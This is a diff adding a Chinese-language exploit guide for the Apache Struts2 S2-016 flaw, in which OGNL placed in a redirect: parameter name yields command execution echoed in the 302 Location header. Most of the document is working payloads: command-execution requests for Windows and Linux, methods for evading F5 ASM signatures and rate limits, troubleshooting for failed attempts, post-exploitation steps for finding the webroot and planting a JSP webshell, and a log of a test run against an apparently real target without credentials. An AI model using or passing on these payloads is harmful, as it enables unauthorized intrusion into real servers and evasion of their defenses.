@@ -1,0 +1,112 @@
+# Struts2 S2-016 redirect: 参数名 OGNL → 命令执行回显（302 Location）
+
+## 前置条件
+
+1. 目标暴露 `*.action` 入口（本例 `POST /<APP>/login.action`），**匿名可达、无需 Cookie/会话/账号**。
+2. `struts2-core` 在 2.0.0–2.3.15.1（S2-016 影响区间），`DefaultActionMapper` 未关闭
+   `redirect:` / `redirectAction:` / `action:` 前缀剥离。
+3. 客户端**直连**：`curl --noproxy '*'`；Python `requests.Session().trust_env=False`。
+   缺少这一步时本机 fake-ip/代理会返回代理页，造成假阴/假阳。
+4. 请求体 `Content-Type: application/x-www-form-urlencoded`，payload 放在**参数名**里，值随便给（如 `=1`）。
+5. UA 用正常浏览器 UA，请求间隔 ≥3s（有 F5 ASM 时按频率叠加阻断）。
+
+## 0) 基线：确认求值通道
+
+```http
+POST /<APP>/login.action HTTP/1.1
+Host: <HOST>
+Content-Type: application/x-www-form-urlencoded
+
+redirect:${1%2B1}=1
+```
+```http
+HTTP/1.1 302 Found
+Location: http://<HOST>:<PORT>/<APP>/2
+```
+
+> `+` 必须写 `%2B`。裸 `+` 会被 form 解码成空格，表达式变成 `1 1` 而失败。
+
+## 1) 命令执行 + 回显（Windows）
+
+```http
+POST /<APP>/login.action HTTP/1.1
+Host: <HOST>
+Content-Type: application/x-www-form-urlencoded
+
+redirect:${new java.util.Scanner(new java.lang.ProcessBuilder({'cmd.exe','/c','whoami'}).start().getInputStream()).nextLine()}=1
+```
+```http
+HTTP/1.1 302 Found
+Location: http://<HOST>:<PORT>/<APP>/<DOMAIN>\<SVCUSER>
+```
+
+同构造替换命令即可：
+
+```http
+# 主机名
+redirect:${new java.util.Scanner(new java.lang.ProcessBuilder({'cmd.exe','/c','hostname'}).start().getInputStream()).nextLine()}=1
+# -> Location .../<HOSTNAME>
+
+# 目录列举（定位 WebSphere 爆炸 WAR / webroot）
+redirect:${new java.util.Scanner(new java.lang.ProcessBuilder({'cmd.exe','/c','dir','/b','E:\\\\Profiles\\\\<APP>\\\\installedApps\\\\<CELL>'}).start().getInputStream()).nextLine()}=1
+# -> Location .../<APP>_war.ear
+
+# Linux 目标
+redirect:${new java.util.Scanner(new java.lang.ProcessBuilder({'/bin/sh','-c','id'}).start().getInputStream()).nextLine()}=1
+```
+
+## 2) 为什么能绕 F5 ASM
+
+前置 ASM 的签名命中以下关键字即返回 9819B「Solicitud Rechazada」拦截页：
+
+- `java.io.File` / `java.io.RandomAccessFile` / `java.io.PrintWriter` / `java.io.PrintStream`
+- `com.opensymphony.*`
+
+本构造只用 `java.lang.ProcessBuilder` + `java.lang.Process#getInputStream()` + `java.util.Scanner`，
+不含上述任何类；`.start()` 本身未被拦截。因此命令执行成立且 stdout 可直接带出。
+
+已证否（别重复撞）：
+
+- `new ProcessBuilder(...).start().waitFor()` → 回显为空（单表达式链被截断/被拦）；
+- 静态方法调用 `@java.lang.Math@abs(-5)` → 不被求值；
+- 含 `java.io.*` 的文件读写表达式 → 一律被 ASM 拦。
+
+## 3) 判据
+
+成立：
+- 基线 `redirect:${1%2B1}=1` 的 Location 路径段为 `2`（而非字面 `${1+1}`）；
+- 替换命令后 Location 段随之变化，且内容是该命令在目标机上的真实输出；
+- 不同命令（whoami / hostname / dir）返回各自对应的、互不相同的结果（排除固定跳转/缓存）。
+
+证伪：
+- 改命令后回显不变，或基线也返回固定字符串 → 不成立；
+- Location 里是编码后的字面 payload → 未求值（版本已修复 / 前缀不对，试 `redirectAction:`、`action:`）；
+- 整页 403 / WAF 挑战页 → 频率或签名问题，不是"洞不存在"。
+
+## 4) 常见失败原因
+
+| 现象 | 原因 |
+|---|---|
+| Location 是字面 `%24%7B1%2B1%7D` | 未命中原语/已修复；换 `redirectAction:`、`action:` 前缀重试 |
+| Location 是 `.../1 1` 或被截断 | 裸 `+` 被解码成空格，必须 `%2B`；含 `=`/`#` 需 `%3D` |
+| Location 只到 `.../` | 表达式返回 null/异常；`nextLine()` 无输出，或链被截断（去掉 `waitFor()`） |
+| 响应是 200 页面/502 | 代理未绕开，缺 `--noproxy '*'` / `trust_env=False` |
+| 看不到结果 | 只看了 body；结果在 302 的 `Location` 头，必须 `-D -` |
+| 403 / 9819B 拦截页 | 表达式含被签名关键字，或请求过快（≥3s），或参数放在 query 而非 body |
+| 命令含空格失败 | 参数用字符串数组逗号分隔，不要用 `+` 拼接 |
+
+## 5) 后续控制面（拿到 RCE 之后）
+
+1. `dir /b E:\Profiles\<APP>\installedApps\<CELL>` 定位 `<APP>_war.ear`；
+2. 继续向下枚举到 `.war` 的爆炸目录（WebSphere 通常为 `<ear>\<war>.war\`），即应用 webroot，
+   对应 URL 前缀 `/<APP>/`；
+3. 具备写文件能力时可落 JSP WebShell；写文件同样要避开 `java.io.*` 签名，
+   用 `cmd.exe /c` 重定向或 PowerShell `-enc`（base64）传内容，注意 `>`、`&`、`|` 在 URL
+   编码中的处理，以及 Location 单行回显限制（写文件后回 `ok`，再另发请求访问 JSP）。
+
+## 6) 实测记录（脱敏）
+
+- 2026-11-10T05:25–05:27Z，curl 7.81 `-sk --noproxy '*'`，5 请求、间隔 ≥3s、无凭据；
+- 基线 → `/2`；whoami → 域账号 `<DOMAIN>\<SVCUSER>`；hostname → `<HOSTNAME>`；
+  `dir /b` → `<APP>_war.ear`；
+- 同日对照：`java.io.*` / `PrintWriter` / `com.opensymphony.*` 表达式返回 9819B 拦截页。
